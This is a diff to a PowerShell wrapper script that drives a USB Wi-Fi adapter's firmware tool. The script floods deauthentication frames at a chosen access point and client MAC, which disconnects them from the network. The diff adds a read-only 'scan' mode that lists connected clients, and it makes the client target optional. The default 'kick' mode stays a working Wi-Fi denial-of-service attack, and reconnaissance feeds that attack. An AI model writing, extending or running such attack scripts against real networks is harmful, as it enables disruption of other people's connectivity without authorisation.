@@ -4,10 +4,11 @@
 param(
     [Parameter(Mandatory=$true)] [string]$Bssid,
     [Parameter(Mandatory=$true)] [int]$Freq,
-    [Parameter(Mandatory=$true)] [string]$Client,
+    [string]$Client = '',
     [int]$FloodSecs = 10,
     [int]$Reason = 1,
     [int]$TailSecs = 10,
+    [string]$Mode = 'kick',
     [string]$InstanceId = 'USB\VID_A69C&PID_8D83\20220103',
     [string]$VendorService = 'aicusbwifi',
     [string]$VendorInf = 'oem410.inf',
@@ -87,7 +88,14 @@ try {
     Log "WinUSB bound: $svc"
 
     $env:AIC_NOHALT='1'
-    $args = @('aic_kick_flood', $Bssid, "$Freq", $Client, "$FloodSecs", "$Reason", "$TailSecs")
+    if ($Mode -eq 'scan') {
+        # read-only: escanea clientes, NO transmite (count=0)
+        $scanSecs = [Math]::Max(1,$FloodSecs); $obs = [Math]::Max(1,$TailSecs)
+        $args = @('aic_deauth_client', $Bssid, "$Freq", "$scanSecs", "0", "$obs")
+    } else {
+        if (-not $Client) { throw "Mode kick requiere -Client MAC" }
+        $args = @('aic_kick_flood', $Bssid, "$Freq", $Client, "$FloodSecs", "$Reason", "$TailSecs")
+    }
     Log "running: aic_fw.exe $($args -join ' ')"
     $out = & $Exe @args 2>&1
     $out | ForEach-Object { Log "$_" }
